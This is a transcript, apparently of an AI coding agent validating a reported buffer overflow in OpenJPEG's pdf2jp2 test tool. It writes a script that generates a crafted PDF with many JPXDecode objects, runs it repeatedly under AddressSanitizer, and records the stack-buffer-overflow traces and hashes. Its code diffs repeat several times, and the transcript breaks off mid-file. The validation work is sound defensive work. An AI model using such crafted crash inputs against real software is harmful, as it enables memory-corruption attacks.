+@@ -0,0 +1,26 @@
++#!/usr/bin/env python3
++from pathlib import Path
++
++OUT = Path(__file__).resolve().parents[1] / "inputs" / "many_jpxdecode.pdf"
++CHUNK = 4087
++COUNT = 33
++
++
++def main() -> None:
++    OUT.parent.mkdir(parents=True, exist_ok=True)
++    with OUT.open("wb") as f:
++        f.write(b"%PDF-1.4\n")
++        for i in range(COUNT):
++            marker = (
++                f"obj{i}<</Subtype/Image/Filter/JPXDecode]/Length  1/"
++                "Width 1/BitsPerComponent 8/Height 1>>stream\nA\nendstream\n"
++            ).encode("ascii")
++            f.write(marker)
++            if len(marker) < CHUNK:
++                f.write(b" " * (CHUNK - len(marker)))
++        f.write(b"%%EOF\n")
++    print(OUT)
++
++
++if __name__ == "__main__":
++    main()
+diff --git a/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..1fbb07e1de2b2664496bb2766212dde2174fecb4
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+@@ -0,0 +1,5 @@
++#!/bin/sh
++set -eu
++
++case_dir="$(CDPATH= cd -- "$(dirname -- "$0")/.." && pwd)"
++"$case_dir/build/pdf2jp2_asan" "$case_dir/inputs/many_jpxdecode.pdf"
+
+codex
+The ASan build and input are ready. I’m running the PoC under the validator wrapper twice now to check reproducibility and capture sanitizer logs in the case workspace.
+exec
+/bin/bash -lc 'python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/validate_case.py run --out /home/kery-qi/yf/openjpeg/row-validation-output/case-004 --cwd /home/kery-qi/yf/openjpeg/row-validation-output/case-004 --timeout 10 -- /home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan /home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs/many_jpxdecode.pdf' in /home/kery-qi/yf/openjpeg
+exec
+/bin/bash -lc 'python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/validate_case.py run --out /home/kery-qi/yf/openjpeg/row-validation-output/case-004 --cwd /home/kery-qi/yf/openjpeg/row-validation-output/case-004 --timeout 10 -- /home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan /home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs/many_jpxdecode.pdf' in /home/kery-qi/yf/openjpeg
+ succeeded in 1161ms:
+{
+  "artifact_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/artifacts",
+  "classification": {
+    "findings": [
+      {
+        "detail": "stack-buffer-overflow",
+        "sanitizer": "ASan"
+      },
+      {
+        "detail": "ASan",
+        "sanitizer": "ASan"
+      },
+      {
+        "detail": "ASan",
+        "sanitizer": "ASan"
+      }
+    ],
+    "sanitizer_detected": true,
+    "sanitizers": [
+      "ASan"
+    ]
+  },
+  "command": [
+    "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan",
+    "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs/many_jpxdecode.pdf"
+  ],
+  "cwd": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004",
+  "duration_seconds": 1.172535,
+  "env": {
+    "ASAN_OPTIONS": "abort_on_error=1:symbolize=1:detect_leaks=0:allocator_may_return_null=1",
+    "LSAN_OPTIONS": "detect_leaks=0",
+    "MSAN_OPTIONS": "halt_on_error=1:symbolize=1",
+    "TSAN_OPTIONS": "halt_on_error=1",
+    "UBSAN_OPTIONS": "halt_on_error=1:print_stacktrace=1"
+  },
+  "exit_code": -6,
+  "finished_utc": "2026-06-03T17:35:19.523154+00:00",
+  "id": "case-004",
+  "input_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs",
+  "output_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004",
+  "poc_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/pocs",
+  "started_utc": "2026-06-03T17:35:18.350619+00:00",
+  "stderr": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs/20260603T173518Z.stderr.txt",
+  "stdout": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs/20260603T173518Z.stdout.txt",
+  "timed_out": false,
+  "timeout_seconds": 10.0
+}
+
+diff --git a/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+new file mode 100644
+index 0000000000000000000000000000000000000000..e9ace0835c3f0c05d9282cd1aa15f94064b40505
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+@@ -0,0 +1,26 @@
++#!/usr/bin/env python3
++from pathlib import Path
++
++OUT = Path(__file__).resolve().parents[1] / "inputs" / "many_jpxdecode.pdf"
++CHUNK = 4087
++COUNT = 33
++
++
++def main() -> None:
++    OUT.parent.mkdir(parents=True, exist_ok=True)
++    with OUT.open("wb") as f:
++        f.write(b"%PDF-1.4\n")
++        for i in range(COUNT):
++            marker = (
++                f"obj{i}<</Subtype/Image/Filter/JPXDecode]/Length  1/"
++                "Width 1/BitsPerComponent 8/Height 1>>stream\nA\nendstream\n"
++            ).encode("ascii")
++            f.write(marker)
++            if len(marker) < CHUNK:
++                f.write(b" " * (CHUNK - len(marker)))
++        f.write(b"%%EOF\n")
++    print(OUT)
++
++
++if __name__ == "__main__":
++    main()
+diff --git a/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..1fbb07e1de2b2664496bb2766212dde2174fecb4
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+@@ -0,0 +1,5 @@
++#!/bin/sh
++set -eu
++
++case_dir="$(CDPATH= cd -- "$(dirname -- "$0")/.." && pwd)"
++"$case_dir/build/pdf2jp2_asan" "$case_dir/inputs/many_jpxdecode.pdf"
+
+ succeeded in 2174ms:
+{
+  "artifact_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/artifacts",
+  "classification": {
+    "findings": [
+      {
+        "detail": "stack-buffer-overflow",
+        "sanitizer": "ASan"
+      },
+      {
+        "detail": "ASan",
+        "sanitizer": "ASan"
+      },
+      {
+        "detail": "ASan",
+        "sanitizer": "ASan"
+      }
+    ],
+    "sanitizer_detected": true,
+    "sanitizers": [
+      "ASan"
+    ]
+  },
+  "command": [
+    "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan",
+    "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs/many_jpxdecode.pdf"
+  ],
+  "cwd": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004",
+  "duration_seconds": 2.177829,
+  "env": {
+    "ASAN_OPTIONS": "abort_on_error=1:symbolize=1:detect_leaks=0:allocator_may_return_null=1",
+    "LSAN_OPTIONS": "detect_leaks=0",
+    "MSAN_OPTIONS": "halt_on_error=1:symbolize=1",
+    "TSAN_OPTIONS": "halt_on_error=1",
+    "UBSAN_OPTIONS": "halt_on_error=1:print_stacktrace=1"
+  },
+  "exit_code": -6,
+  "finished_utc": "2026-06-03T17:35:20.535195+00:00",
+  "id": "case-004",
+  "input_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs",
+  "output_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004",
+  "poc_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/pocs",
+  "started_utc": "2026-06-03T17:35:18.357366+00:00",
+  "stderr": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs/20260603T173518Z.stderr.txt",
+  "stdout": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs/20260603T173518Z.stdout.txt",
+  "timed_out": false,
+  "timeout_seconds": 10.0
+}
+
+codex
+Both parallel runs triggered ASan, but they raced into the same timestamped log filename. I’m rerunning sequentially so the report can cite distinct captured runs.
+exec
+/bin/bash -lc 'python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/validate_case.py run --out /home/kery-qi/yf/openjpeg/row-validation-output/case-004 --cwd /home/kery-qi/yf/openjpeg/row-validation-output/case-004 --timeout 10 -- /home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan /home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs/many_jpxdecode.pdf && sleep 1 && python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/validate_case.py run --out /home/kery-qi/yf/openjpeg/row-validation-output/case-004 --cwd /home/kery-qi/yf/openjpeg/row-validation-output/case-004 --timeout 10 -- /home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan /home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs/many_jpxdecode.pdf' in /home/kery-qi/yf/openjpeg
+diff --git a/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+new file mode 100644
+index 0000000000000000000000000000000000000000..e9ace0835c3f0c05d9282cd1aa15f94064b40505
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+@@ -0,0 +1,26 @@
++#!/usr/bin/env python3
++from pathlib import Path
++
++OUT = Path(__file__).resolve().parents[1] / "inputs" / "many_jpxdecode.pdf"
++CHUNK = 4087
++COUNT = 33
++
++
++def main() -> None:
++    OUT.parent.mkdir(parents=True, exist_ok=True)
++    with OUT.open("wb") as f:
++        f.write(b"%PDF-1.4\n")
++        for i in range(COUNT):
++            marker = (
++                f"obj{i}<</Subtype/Image/Filter/JPXDecode]/Length  1/"
++                "Width 1/BitsPerComponent 8/Height 1>>stream\nA\nendstream\n"
++            ).encode("ascii")
++            f.write(marker)
++            if len(marker) < CHUNK:
++                f.write(b" " * (CHUNK - len(marker)))
++        f.write(b"%%EOF\n")
++    print(OUT)
++
++
++if __name__ == "__main__":
++    main()
+diff --git a/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..1fbb07e1de2b2664496bb2766212dde2174fecb4
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+@@ -0,0 +1,5 @@
++#!/bin/sh
++set -eu
++
++case_dir="$(CDPATH= cd -- "$(dirname -- "$0")/.." && pwd)"
++"$case_dir/build/pdf2jp2_asan" "$case_dir/inputs/many_jpxdecode.pdf"
+
+ succeeded in 3330ms:
+{
+  "artifact_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/artifacts",
+  "classification": {
+    "findings": [
+      {
+        "detail": "stack-buffer-overflow",
+        "sanitizer": "ASan"
+      },
+      {
+        "detail": "ASan",
+        "sanitizer": "ASan"
+      },
+      {
+        "detail": "ASan",
+        "sanitizer": "ASan"
+      }
+    ],
+    "sanitizer_detected": true,
+    "sanitizers": [
+      "ASan"
+    ]
+  },
+  "command": [
+    "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan",
+    "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs/many_jpxdecode.pdf"
+  ],
+  "cwd": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004",
+  "duration_seconds": 1.146951,
+  "env": {
+    "ASAN_OPTIONS": "abort_on_error=1:symbolize=1:detect_leaks=0:allocator_may_return_null=1",
+    "LSAN_OPTIONS": "detect_leaks=0",
+    "MSAN_OPTIONS": "halt_on_error=1:symbolize=1",
+    "TSAN_OPTIONS": "halt_on_error=1",
+    "UBSAN_OPTIONS": "halt_on_error=1:print_stacktrace=1"
+  },
+  "exit_code": -6,
+  "finished_utc": "2026-06-03T17:35:41.286727+00:00",
+  "id": "case-004",
+  "input_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs",
+  "output_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004",
+  "poc_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/pocs",
+  "started_utc": "2026-06-03T17:35:40.139776+00:00",
+  "stderr": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs/20260603T173540Z.stderr.txt",
+  "stdout": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs/20260603T173540Z.stdout.txt",
+  "timed_out": false,
+  "timeout_seconds": 10.0
+}
+{
+  "artifact_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/artifacts",
+  "classification": {
+    "findings": [
+      {
+        "detail": "stack-buffer-overflow",
+        "sanitizer": "ASan"
+      },
+      {
+        "detail": "ASan",
+        "sanitizer": "ASan"
+      },
+      {
+        "detail": "ASan",
+        "sanitizer": "ASan"
+      }
+    ],
+    "sanitizer_detected": true,
+    "sanitizers": [
+      "ASan"
+    ]
+  },
+  "command": [
+    "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan",
+    "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs/many_jpxdecode.pdf"
+  ],
+  "cwd": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004",
+  "duration_seconds": 1.157196,
+  "env": {
+    "ASAN_OPTIONS": "abort_on_error=1:symbolize=1:detect_leaks=0:allocator_may_return_null=1",
+    "LSAN_OPTIONS": "detect_leaks=0",
+    "MSAN_OPTIONS": "halt_on_error=1:symbolize=1",
+    "TSAN_OPTIONS": "halt_on_error=1",
+    "UBSAN_OPTIONS": "halt_on_error=1:print_stacktrace=1"
+  },
+  "exit_code": -6,
+  "finished_utc": "2026-06-03T17:35:43.484389+00:00",
+  "id": "case-004",
+  "input_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs",
+  "output_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004",
+  "poc_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/pocs",
+  "started_utc": "2026-06-03T17:35:42.327193+00:00",
+  "stderr": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs/20260603T173542Z.stderr.txt",
+  "stdout": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs/20260603T173542Z.stdout.txt",
+  "timed_out": false,
+  "timeout_seconds": 10.0
+}
+
+codex
+The sequential runs are reproducible: ASan reports `stack-buffer-overflow` with abort exit code in both captures. I’m extracting the relevant stack/source details and hashes for the final reports.
+exec
+/bin/bash -lc "sed -n '1,90p' /home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs/20260603T173540Z.stderr.txt" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+=================================================================
+==1260934==ERROR: AddressSanitizer: stack-buffer-overflow on address 0x7c95a7e00140 at pc 0x558dcf4c7808 bp 0x7ffe1bd86b90 sp 0x7ffe1bd86b80
+WRITE of size 8 at 0x7c95a7e00140 thread T0
+    #0 0x558dcf4c7807 in main /home/kery-qi/yf/openjpeg/tests/pdf2jp2.c:88
+    #1 0x7c95a982a1c9 in __libc_start_call_main ../sysdeps/nptl/libc_start_call_main.h:58
+    #2 0x7c95a982a28a in __libc_start_main_impl ../csu/libc-start.c:360
+    #3 0x558dcf4c7424 in _start (/home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan+0x2424) (BuildId: db78bfd0d2b39c24ee9411f1eaf39f1865b1993f)
+
+Address 0x7c95a7e00140 is located in stack of thread T0 at offset 320 in frame
+    #0 0x558dcf4c74f8 in main /home/kery-qi/yf/openjpeg/tests/pdf2jp2.c:52
+
+  This frame has 7 object(s):
+    [48, 52) 'len' (line 98)
+    [64, 320) 'offsets' (line 55) <== Memory access at offset 320 overflows this variable
+    [384, 392) 'needle2' (line 112)
+    [416, 426) 'needle' (line 62)
+    [448, 960) 'buffer' (line 56)
+    [1024, 1536) 'jp2fn' (line 120)
+    [1600, 5696) 'haystack' (line 61)
+HINT: this may be a false positive if your program uses some custom stack unwind mechanism, swapcontext or vfork
+      (longjmp and C++ exceptions *are* supported)
+SUMMARY: AddressSanitizer: stack-buffer-overflow /home/kery-qi/yf/openjpeg/tests/pdf2jp2.c:88 in main
+Shadow bytes around the buggy address:
+  0x7c95a7dffe80: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
+  0x7c95a7dfff00: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
+  0x7c95a7dfff80: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
+  0x7c95a7e00000: f1 f1 f1 f1 f1 f1 04 f2 00 00 00 00 00 00 00 00
+  0x7c95a7e00080: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
+=>0x7c95a7e00100: 00 00 00 00 00 00 00 00[f2]f2 f2 f2 f2 f2 f2 f2
+  0x7c95a7e00180: 00 f2 f2 f2 00 02 f2 f2 00 00 00 00 00 00 00 00
+  0x7c95a7e00200: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
+  0x7c95a7e00280: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
+  0x7c95a7e00300: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
+  0x7c95a7e00380: 00 00 00 00 00 00 00 00 f2 f2 f2 f2 f2 f2 f2 f2
+Shadow byte legend (one shadow byte represents 8 application bytes):
+  Addressable:           00
+  Partially addressable: 01 02 03 04 05 06 07 
+  Heap left redzone:       fa
+  Freed heap region:       fd
+  Stack left redzone:      f1
+  Stack mid redzone:       f2
+  Stack right redzone:     f3
+  Stack after return:      f5
+  Stack use after scope:   f8
+  Global redzone:          f9
+  Global init order:       f6
+  Poisoned by user:        f7
+  Container overflow:      fc
+  Array cookie:            ac
+  Intra object redzone:    bb
+  ASan internal:           fe
+  Left alloca redzone:     ca
+  Right alloca redzone:    cb
+==1260934==ABORTING
+
+exec
+/bin/bash -lc "sed -n '1,90p' /home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs/20260603T173542Z.stderr.txt" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+=================================================================
+==1260993==ERROR: AddressSanitizer: stack-buffer-overflow on address 0x74acae400140 at pc 0x58b6322ca808 bp 0x7ffca47a9a90 sp 0x7ffca47a9a80
+WRITE of size 8 at 0x74acae400140 thread T0
+    #0 0x58b6322ca807 in main /home/kery-qi/yf/openjpeg/tests/pdf2jp2.c:88
+    #1 0x74acafe2a1c9 in __libc_start_call_main ../sysdeps/nptl/libc_start_call_main.h:58
+    #2 0x74acafe2a28a in __libc_start_main_impl ../csu/libc-start.c:360
+    #3 0x58b6322ca424 in _start (/home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan+0x2424) (BuildId: db78bfd0d2b39c24ee9411f1eaf39f1865b1993f)
+
+Address 0x74acae400140 is located in stack of thread T0 at offset 320 in frame
+    #0 0x58b6322ca4f8 in main /home/kery-qi/yf/openjpeg/tests/pdf2jp2.c:52
+
+  This frame has 7 object(s):
+    [48, 52) 'len' (line 98)
+    [64, 320) 'offsets' (line 55) <== Memory access at offset 320 overflows this variable
+    [384, 392) 'needle2' (line 112)
+    [416, 426) 'needle' (line 62)
+    [448, 960) 'buffer' (line 56)
+    [1024, 1536) 'jp2fn' (line 120)
+    [1600, 5696) 'haystack' (line 61)
+HINT: this may be a false positive if your program uses some custom stack unwind mechanism, swapcontext or vfork
+      (longjmp and C++ exceptions *are* supported)
+SUMMARY: AddressSanitizer: stack-buffer-overflow /home/kery-qi/yf/openjpeg/tests/pdf2jp2.c:88 in main
+Shadow bytes around the buggy address:
+  0x74acae3ffe80: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
+  0x74acae3fff00: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
+  0x74acae3fff80: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
+  0x74acae400000: f1 f1 f1 f1 f1 f1 04 f2 00 00 00 00 00 00 00 00
+  0x74acae400080: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
+=>0x74acae400100: 00 00 00 00 00 00 00 00[f2]f2 f2 f2 f2 f2 f2 f2
+  0x74acae400180: 00 f2 f2 f2 00 02 f2 f2 00 00 00 00 00 00 00 00
+  0x74acae400200: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
+  0x74acae400280: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
+  0x74acae400300: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
+  0x74acae400380: 00 00 00 00 00 00 00 00 f2 f2 f2 f2 f2 f2 f2 f2
+Shadow byte legend (one shadow byte represents 8 application bytes):
+  Addressable:           00
+  Partially addressable: 01 02 03 04 05 06 07 
+  Heap left redzone:       fa
+  Freed heap region:       fd
+  Stack left redzone:      f1
+  Stack mid redzone:       f2
+  Stack right redzone:     f3
+  Stack after return:      f5
+  Stack use after scope:   f8
+  Global redzone:          f9
+  Global init order:       f6
+  Poisoned by user:        f7
+  Container overflow:      fc
+  Array cookie:            ac
+  Intra object redzone:    bb
+  ASan internal:           fe
+  Left alloca redzone:     ca
+  Right alloca redzone:    cb
+==1260993==ABORTING
+
+exec
+/bin/bash -lc 'sha256sum /home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan /home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs/many_jpxdecode.pdf /home/kery-qi/yf/openjpeg/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py /home/kery-qi/yf/openjpeg/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh' in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+f97a00733eda6fe28c71667ed13d369e70b411f54df72a955be8f12af45068a6  /home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan
+0904c4cc1a74e47444a578330d2c0b9d2cd506773587657748d447f487cd2c66  /home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs/many_jpxdecode.pdf
+78edda8294183561bb1f56f56855bc7fb9fb8d6bd2a40e60d58b59621bcd3f40  /home/kery-qi/yf/openjpeg/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+a1cce06e223bce289559b0006c9a18a462391c38c47655e3eb592bf6030c03a4  /home/kery-qi/yf/openjpeg/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+
+exec
+/bin/bash -lc 'python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/validate_case.py summarize --out /home/kery-qi/yf/openjpeg/row-validation-output/case-004' in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+/home/kery-qi/yf/openjpeg/row-validation-output/case-004/summary.runs.md
+
+diff --git a/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+new file mode 100644
+index 0000000000000000000000000000000000000000..e9ace0835c3f0c05d9282cd1aa15f94064b40505
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+@@ -0,0 +1,26 @@
++#!/usr/bin/env python3
++from pathlib import Path
++
++OUT = Path(__file__).resolve().parents[1] / "inputs" / "many_jpxdecode.pdf"
++CHUNK = 4087
++COUNT = 33
++
++
++def main() -> None:
++    OUT.parent.mkdir(parents=True, exist_ok=True)
++    with OUT.open("wb") as f:
++        f.write(b"%PDF-1.4\n")
++        for i in range(COUNT):
++            marker = (
++                f"obj{i}<</Subtype/Image/Filter/JPXDecode]/Length  1/"
++                "Width 1/BitsPerComponent 8/Height 1>>stream\nA\nendstream\n"
++            ).encode("ascii")
++            f.write(marker)
++            if len(marker) < CHUNK:
++                f.write(b" " * (CHUNK - len(marker)))
++        f.write(b"%%EOF\n")
++    print(OUT)
++
++
++if __name__ == "__main__":
++    main()
+diff --git a/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..1fbb07e1de2b2664496bb2766212dde2174fecb4
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+@@ -0,0 +1,5 @@
++#!/bin/sh
++set -eu
++
++case_dir="$(CDPATH= cd -- "$(dirname -- "$0")/.." && pwd)"
++"$case_dir/build/pdf2jp2_asan" "$case_dir/inputs/many_jpxdecode.pdf"
+
+codex
+The stack trace points directly to the suspected function and source line, and ASan identifies the overflowed local object as `offsets`. I’m replacing the report template with an evidence-backed verdict now, then I’ll run the completion gates and generate the Chinese summary.
+exec
+/bin/bash -lc "sed -n '1,220p' /home/kery-qi/yf/openjpeg/row-validation-output/case-004/summary.runs.md" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+# Sanitizer Validation Run Summary
+
+- Repository: /home/kery-qi/yf/openjpeg
+- Commit: 6c4a29b00211eb0430fa0e5e890f1ce5c80f409f
+- Binary: /home/kery-qi/yf/openjpeg/build/bin
+- Binary SHA-256: None
+- Case: case-004
+- File: tests/pdf2jp2.c
+- Function: main
+- Type: Buffer Overflow
+- Runs: 3
+- Sanitizer detected: ASan
+
+exec
+/bin/bash -lc "sed -n '1,240p' /home/kery-qi/yf/openjpeg/row-validation-output/case-004/reports/case.md" in /home/kery-qi/yf/openjpeg
+exec
+/bin/bash -lc "sed -n '1,220p' /home/kery-qi/yf/openjpeg/row-validation-output/case-004/case.json && sed -n '1,220p' /home/kery-qi/yf/openjpeg/row-validation-output/case-004/manifest.json" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+# case-004 - sanitizer validation report
+
+## Verdict
+
+- Status: pending
+- Sanitizer evidence: pending
+- Reason: pending
+
+## Target
+
+- Repository: /home/kery-qi/yf/openjpeg
+- Commit: 6c4a29b00211eb0430fa0e5e890f1ce5c80f409f
+- Worktree dirty at init: True
+- Binary: /home/kery-qi/yf/openjpeg/build/bin
+- Binary SHA-256: None
+- Sanitizer family: 
+
+## Validation Mode
+
+- Mode: pending
+- Mode reason: pending
+- Confirming target: pending
+- Auxiliary harness used: pending
+
+## Harness Details
+
+- Harness used: pending
+- Harness necessity: pending
+- Related library: pending
+- Related library API/entrypoint: pending
+- Harness design rationale: pending
+- Harness evidence role: pending
+
+## Workspace
+
+- Output directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-004
+- Workspace directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/workspace
+- Build directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/build
+- PoC directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/pocs
+- Input directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs
+- Run directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs
+- Artifact directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/artifacts
+- Shared read-only artifacts: pending
+
+## Case
+
+- ID: case-004
+- File: tests/pdf2jp2.c
+- Function: main
+- Type: Buffer Overflow
+- Notes: 
+
+## PoC
+
+- Files: pending
+- Command: pending
+- Working directory: pending
+- Environment: ASAN_OPTIONS/UBSAN_OPTIONS/MSAN_OPTIONS/TSAN_OPTIONS/LSAN_OPTIONS captured in run JSON
+- Timeout: pending
+
+## Evidence
+
+- Run log: pending
+- Exit code: pending
+- Sanitizer kind: pending
+- Relevant excerpt: pending
+- Relevant stack/source frames: pending
+
+## Reasoning
+
+pending
+
+## Limitations
+
+pending
+
+## Remediation Hint
+
+pending
+
+ succeeded in 0ms:
+{
+  "artifact_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/artifacts",
+  "build_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/build",
+  "id": "case-004",
+  "input_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs",
+  "output_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004",
+  "poc_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/pocs",
+  "record": {
+    "file": "tests/pdf2jp2.c",
+    "function": "main",
+    "id": "case-004",
+    "type": "Buffer Overflow"
+  },
+  "report_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/reports",
+  "run_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs",
+  "tmp_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/tmp",
+  "workspace_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-004/workspace"
+}
+{
+  "binary": "/home/kery-qi/yf/openjpeg/build/bin",
+  "binary_sha256": null,
+  "created_utc": "2026-06-03T17:33:35.492345+00:00",
+  "record_source": "",
+  "record_source_type": "record_json",
+  "repo": "/home/kery-qi/yf/openjpeg",
+  "repo_commit": "6c4a29b00211eb0430fa0e5e890f1ce5c80f409f",
+  "repo_dirty": true
+}
+
+diff --git a/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+new file mode 100644
+index 0000000000000000000000000000000000000000..e9ace0835c3f0c05d9282cd1aa15f94064b40505
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+@@ -0,0 +1,26 @@
++#!/usr/bin/env python3
++from pathlib import Path
++
++OUT = Path(__file__).resolve().parents[1] / "inputs" / "many_jpxdecode.pdf"
++CHUNK = 4087
++COUNT = 33
++
++
++def main() -> None:
++    OUT.parent.mkdir(parents=True, exist_ok=True)
++    with OUT.open("wb") as f:
++        f.write(b"%PDF-1.4\n")
++        for i in range(COUNT):
++            marker = (
++                f"obj{i}<</Subtype/Image/Filter/JPXDecode]/Length  1/"
++                "Width 1/BitsPerComponent 8/Height 1>>stream\nA\nendstream\n"
++            ).encode("ascii")
++            f.write(marker)
++            if len(marker) < CHUNK:
++                f.write(b" " * (CHUNK - len(marker)))
